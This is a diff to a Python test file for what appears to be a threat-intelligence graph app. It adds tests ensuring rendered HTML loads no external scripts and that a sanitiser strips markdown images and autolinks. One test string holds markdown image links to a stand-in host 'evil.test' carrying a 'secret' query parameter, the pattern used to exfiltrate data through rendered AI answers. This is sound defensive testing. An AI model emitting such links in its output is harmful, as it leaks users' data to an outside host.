@@ -5,6 +5,7 @@ from app.components import (
     NODE_COLORS,
     exposure_df,
     md_escape,
+    safe_answer_markdown,
     subgraph_html,
 )
 
@@ -132,3 +133,23 @@ def test_md_escape():
 def test_title_has_name_escaped():
     html = subgraph_html(FakeDB([_row("A", "B", sn="AT&T", dn="x")]), {"A", "B"})
     assert "AT\\u0026amp;T - A" in html
+
+
+def test_subgraph_html_makes_no_external_asset_requests(fake_db_rows):
+    import re
+
+    html = subgraph_html(fake_db_rows, {"G0001", "T1190"})
+    assert not re.search(r"<script[^>]*\ssrc=[\"']https?://", html)
+    assert not re.search(r"<link[^>]*\shref=[\"']https?://", html)
+    assert "cdn.jsdelivr.net" not in html
+
+
+def test_safe_answer_markdown_strips_images_and_autolinks():
+    text = (
+        "See ![x](http://evil.test/?q=secret) and ![](https://e.test/a.png) "
+        "then <https://evil.test/p> and https://evil.test/raw?x=1 plus "
+        "[advisory](https://cisa.gov/aa) [F1] T1190."
+    )
+    out = safe_answer_markdown(text)
+    assert "evil.test" not in out and "e.test" not in out and "![" not in out
+    assert "advisory" in out and "[F1]" in out and "T1190" in out
